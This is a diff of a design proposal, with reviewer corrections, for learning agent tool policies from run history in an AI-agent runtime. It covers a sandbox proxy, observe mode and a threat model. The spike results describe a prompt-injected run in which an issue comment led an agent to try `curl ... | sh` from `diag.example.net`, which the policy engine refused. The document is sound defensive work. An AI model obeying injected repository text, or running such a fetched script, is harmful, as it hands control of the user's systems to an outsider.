@@ -48,7 +48,7 @@ Everything in this section was checked against the code on `v1.13.0-next.1`.
 | Recording, `.halo/recordings/<runId>.jsonl` (`Recorder`, `readRecording`) | Run args and pipeline; each agent answer with its `toolCalls: {name, args}` (unredacted) and `cost`; each tool result by `target` with a `fingerprint`; approval, yield and listen answers; `end.status` | Which agent and stage made a tool call, its effect and policy decision, violations, scopes, remote audits, owner, `priced`. `name` is the model-facing function name (`Repo__run`, from `toolKit`) in real runs, but the target (`Repo.run`) in mocked ones. Tool results carry no arguments |
 | When recordings exist | `halo run` and `halo debug`; `halo serve` only with `recordings.serve` (`src/serve/server.ts`); newest 50 kept (`pruneRecordings`) | Not made with `--mock`, `--mocks`, `halo test`, `--checkpoint`, replay or rewind (`cmdRun`, `src/cli.ts`). Confirmed by running `halo test` on the blueprint: no recording written |
 | Telemetry, `.halo/telemetry.db` (`toTelemetryRow`) | Run start (`owner`) and end (status, cost); `llm_call` (prompt, output, cost); `tool_call` (target, output) | No tool arguments, no agent on tool rows, no `priced`. Drops `agent_tool`, `violation`, `remote`, `scope` and `wallet` events (the `default` case). Keeps 100 runs |
-| `RunMeta` (`context.meta`) | `calls[]` (`CallRecord` with `agent`, `stage`, `cost`, `priced`); `violations[]` (`policy`, `rule`, `message`, `phase`); `remote[]` (`RemoteAudit`: host, user, `argv`, outcome, agent); `scopes[]` (`EffectiveScope` plus pipeline, stage and branch); `owner` | Not persisted for a finished run. Printed only by `halo run --json`, and saved in a `RunSnapshot` only while paused or checkpointed. `Violation` has no structured target or arguments |
+| `RunMeta` (`context.meta`) | `calls[]` (`CallRecord` with `agent`, `stage`, `cost`, `priced`); `violations[]` (`policy`, `rule`, `message`, `phase`); `remote[]` (`RemoteAudit`: host, user, `argv`, outcome, agent); `scopes[]` (`EffectiveScope` plus pipeline, stage and branch); `owner` | Not persisted for a finished run. Printed only by `halo run --json`, and saved in a `RunSnapshot` only while paused or checkpointed. `halo serve` keeps the last 500 `RunResult`s in memory only (`recent`). `Violation` has no structured target or arguments |
 | Trace (`TraceEntry`) | Per-stage hashes, `effectsHash`, effective `scopes` and `scopeHash`, chained (`verifyTrace`) | Hashes only, no content |
 | Events (`RuntimeEvent`) | `agent_tool` (agent, target, args after `forLog`, decision `allowed / approved / declined / refused / error`), `violation`, `remote`, `scope` | Only reach `onEvent` listeners. `agent_tool` has no effect, stage or scope label |
 | Sandbox proxy (`PROXY_SCRIPT`, `sandbox-kit.ts`) | `{"blocked": host}` per refusal, surfaced as `blocked` in `Remote.run` results | Hosts reached successfully are never logged. With no `hosts:`, no proxy runs at all (`dockerMachine`), so egress is invisible |
@@ -107,7 +107,7 @@ This is how held-out validation works (section 6), and the spike uses it unchang
 
 - `PolicyEngine` gets a second, observing rule set (proposed `RuntimeConfig.observe?: PolicyDeclaration[]`).
 - Where the real rules allow a call that the observed set refuses, the runtime records an act with `decision: "would_refuse"` and emits a proposed `would_refuse` event. Then it runs the call as it would have anyway.
-- Observed `AllowHosts` runs the sandbox proxy in log-only mode. It allows every public host and still refuses private addresses, as `privateAddress` does today, so it records `reached`.
+- Observed `AllowHosts` runs the sandbox proxy in log-only mode. It allows every public host and still refuses private addresses, as `privateAddress` does today, so it records `reached`. Review: the proxy setup (`startProxy`) also changes the network. The sandbox moves to an `--internal` Docker network, and the proxy passes only HTTP, and `CONNECT` on port 443. So log-only mode also cuts off SSH (`git@github.com:`), `git://`, database and other raw TCP, HTTPS on other ports, and every client that ignores `HTTP_PROXY`. A `reached` host is a name the agent's client sent (SNI or `Host:`). It is logged only after the proxy resolved it and connected. It is lower-cased, its trailing dot is stripped, it is in punycode, and it never starts with `*.`.
 - Observed `AllowFiles` is checked against `read`, `write` and `apply` paths.
 
 What keeps it from reaching production:
@@ -116,7 +116,7 @@ What keeps it from reaching production:
 - `halo serve` refuses to start with `observe` set in `RuntimeConfig`.
 - The run's authority is **exactly** what it would be without the flag. The flag adds records, never permissions, so an accidental `--observe` in production is a logging change, not a security change.
 
-The one behaviour change is that log-only egress refuses private addresses where an unproxied sandbox could reach them. That is stricter, and it's printed.
+Review correction: log-only egress changes more than private addresses. The original text said that was its one behaviour change. It is stricter in every way listed above, and each difference is printed. A run under `--observe` with hosts is therefore *not* the same run. Its agent sees refusals the production run wouldn't, and acts differently afterwards. Its acts are marked `observe: true`, and they validate a candidate but are not evidence for one. Without `AllowHosts` in the observed set, the proxy isn't started and nothing changes.
 
 ### 3. Which runs count: the poisoning problem
 
@@ -128,7 +128,7 @@ A naive learner bakes in whatever the agent did while it was prompt-injected. Ti
 2. Ended `completed`. `halted` is allowed with `--include-halted`; `paused` and `error` never count.
 3. **No violations of any kind** in `facts.violations`. That includes `Block` on input (an injection was *attempted*) and tool refusals (the agent reached past its policy).
 4. No declined approval or rejected `yield`. A person said no to *something* in that run.
-5. Owner. `consumer:*` and anonymous `serve` runs are excluded unless `--owners` says otherwise. Untrusted callers choose inputs.
+5. Owner. `consumer:*` and anonymous `serve` runs are excluded unless `--owners` says otherwise. Untrusted callers choose inputs. Review: the owners `serve` records are `operator` (API, MCP), `user:<name>`, `consumer:<name>` and **`service`**, which covers webhooks and schedules (`server.ts`). CLI runs have no owner. fix-issue runs from a GitHub webhook, so its production runs are all `service` runs, and an outsider wrote every one of their inputs. Excluding `service` leaves fix-issue with no evidence. Including it means the owner rule does nothing there. So the owner rule is not a poisoning defence for webhook pipelines; grounding is (below).
 6. Not a replay, rewind or resume of an excluded run.
 
 **Taint echo** (per act). An argument that appears verbatim in data the same run *read from outside* marks the act as tainted. "Outside" means the results of `read`-effect calls to providers that fetch third-party content: GitHub, the web, mail and MCP. The check covers a command line, a URL, a host, or a path. Tainted commands and hosts are never auto-learned, only flagged. The spike shows why paths are only informational: issue text names the file to fix.
@@ -284,7 +284,7 @@ spike-05 tried `Repo.apply`. All results below are real output of `PolicyEngine`
    1/10  path .env                                           <- SEEN ONCE; SECRET-LIKE PATH
 ```
 
-**Taint echo** flagged exactly one command and one URL: the `curl` line and `https://diag.example.net/check.sh`, both verbatim in `Hub.list_comments`. It also matched `src/paginate.js` in 8 runs, because the issue names the file. That's why path taint is informational only.
+**Taint echo** flagged exactly one command and one URL: the `curl` line and `https://diag.example.net/check.sh`, both verbatim in `Hub.list_comments`. It also matched `src/paginate.js` in 7 of the 10 eligible runs (every run that touched that file), because the issue names the file. That's why path taint is informational only.
 
 **Learned on the 7-run proposal split** (spike-02, 07, 00, 08, 04, 03, 10):
 
@@ -296,7 +296,11 @@ policy DevTools : AllowTools("Repo.list", "Repo.read", "Repo.run", "Repo.write")
 
 Only 2 distinct `npm test -- <file>` values were seen, below the threshold of 3, so they stay exact. Files learned: `src`, `test` and `package.json`.
 
+> **Review correction.** This policy does not follow this proposal's own quorum. `Repo.run` is `external` in the plan, so each command needs 3 runs from 2 inputs (section 3), and in the 7-run split `npm ci`, `git diff --stat` and `npm test -- test/paginate.test.js` were each seen in 2. The spike's quorum filter was a no-op (`c.runs > 1 || true` in `infer.ts`). With the stated rules, the split learns only `npm test` and `npm test -- test/lib/format.test.js`.
+
 **Held out** (spike-01, 06, 09): 1 of 18 agent tool calls refused, in 1 of 3 runs. That one refusal was the injected `curl ... | sh`, refused by `checkCommand` because a pipe isn't one simple command. So the "false-refusal rate" was really 0 of 17 legitimate calls. That is why each refusal is listed for a person.
+
+> **Review correction.** That result depends on seed 1 and on the missing quorum. Rerun with the stated quorum (`scratch/quorum.ts` in the review, not committed): seed 1 still refuses only the injection, but seeds 2 to 5 refuse legitimate commands in the held-out runs (`npm ci`, `git diff --stat`, `npm test -- test/paginate.test.js`). Leave-one-out over the 9 clean runs gives 6 of 9 runs with at least one refusal (67%, 95% CI 35 to 88%). 0 refusals in 2 clean held-out runs has a 95% CI of 0 to 66%, so it can't support a false-refusal claim either way. The poisoned run fell into the held-out side only because of the seed.
 
 **Tightness.** `Dev`'s ceiling from `halo plan` is 7 methods (`Repo.diff/info/list/read/run/upload/write`). Learned: 4, so 3 removed, including `Repo.upload` (external). Commands went from any to 5 exact lines. Golden check: no learned tool outside the ceiling.
 
@@ -316,7 +320,7 @@ Only 2 distinct `npm test -- <file>` values were seen, below the threshold of 3,
 So the patch is A plus E: `DevTools` (tools, commands) and `DevScope` (files, plus hosts once observed, plus budget once costs are real), with `within DevScope` on step 3. Shown to the reviewer:
 
 ```
-FixIssue · 10 eligible of 12 runs · novelty p=0.016 after 7 clean runs, 0.000 after 9 · 4 stable runs
+FixIssue · 10 eligible of 12 runs · novelty p=0.012 (1 singleton in 86 acts) · 1 stable run
   excluded  spike-05 refused DenyTools(Repo.apply) · spike-11 Block(PromptInjection) on input
   Dev  tools 7 → 4   commands any → 5   files whole repo → src, test, package.json (unvalidated: run --observe)
   flagged (not in the patch):
@@ -326,9 +330,11 @@ FixIssue · 10 eligible of 12 runs · novelty p=0.016 after 7 clean runs, 0.000 
   held out (3 runs): 1/18 calls refused → spike-09 curl … | sh  [review: true refusal?]
 ```
 
+> **Review correction.** The mock-up first showed `p=0.016 after 7 clean runs, 0.000 after 9 · 4 stable runs`. Those numbers left out spike-09, which tighten can't do: spike-09 passed every check. Over the 10 eligible runs in time order, new items per run are `7 0 1 0 1 0 0 0 1 0`. So stability is 1 and `p` is 1/86. The figures below are the author's clean-only curve, kept as an illustration of the estimator.
+
 The novelty and stability numbers are from the 9 clean runs in order. New items per run were `7 0 1 0 1 0 0 0 0`, and Good-Turing `p` fell 0.500, 0.118, 0.071, 0.057, 0.070, 0.060, 0.016, 0.014, 0.000. With `p = 0.016` and about 7 acts per run, `1 - 0.984^7` is roughly 11%: the chance that the next run brings something new.
 
-Under the proposed defaults (10 eligible runs, 5 stable), this data is **report-only**: 9 clean runs and 4 stable. The patch above needs `--force`, or one or two more runs. That is the intended behaviour at this sample size.
+Under the proposed defaults (10 eligible runs, 5 stable), this data is **report-only**. It has 10 eligible runs, but only 1 is stable, because the poisoned run added an item (the review corrected this from "9 clean runs and 4 stable"). The patch above needs `--force`, or one or two more runs. That is the intended behaviour at this sample size.
 
 ## Threat model
 
@@ -344,7 +350,7 @@ Under the proposed defaults (10 eligible runs, 5 stable), this data is **report-
 | 6 | **Over-trust of a generated policy** | The report states what it can't learn (`AllowSecrets`, content rules, paths under method-level rules, unvalidated `AllowFiles`). Coverage gates writing. Approvals are never removed. Flagged items default to refused | A person approving every flagged item without reading. The interactive default is N | Snapshot test of the "can't learn" section; non-TTY `--write` never includes flagged items |
 | 7 | **Over-tightening as denial of service.** History lacks a rare but legitimate path (a quarterly job) | Unseen-but-plausible list; held-out refusals listed; `--observe` before enforcing; minimum runs | Truly rare paths need a person to add them | Held-out fixture with a rare method: appears in "would refuse" with its count |
 | 8 | **Learning from mocks** (CI runs make the "evidence") | `mockedAnswers == 0` is required; `halo test` doesn't record anyway | — | A run with one mocked answer is excluded with its reason |
-| 9 | **Observe mode left on in production** | CLI flag only, no syntax; `halo serve` refuses `observe`; the flag adds records, never permissions | Log volume | `halo serve` with `observe` in config fails to start; an observed run's refusals equal an unobserved run's |
+| 9 | **Observe mode left on in production** | CLI flag only, no syntax; `halo serve` refuses `observe`; the flag adds records, never permissions | Log volume. With observed `AllowHosts`, egress is narrower (proxy only: HTTP, and HTTPS on port 443), so that run can fail where production wouldn't | `halo serve` with `observe` in config fails to start; with no observed `AllowHosts`, an observed run's refusals equal an unobserved run's; with it, the differences are printed |
 | 10 | **Unpinned MCP server** renames a tool after learning | Learning is skipped for unpinned MCP tools; `AllowEffects` from runtime effects; the 1.13 drift check | A pinned server's semantics changing behind the same hash-identical definition | Unpinned MCP fixture: reported as "pin first", no rules |
 
 ## Rollout
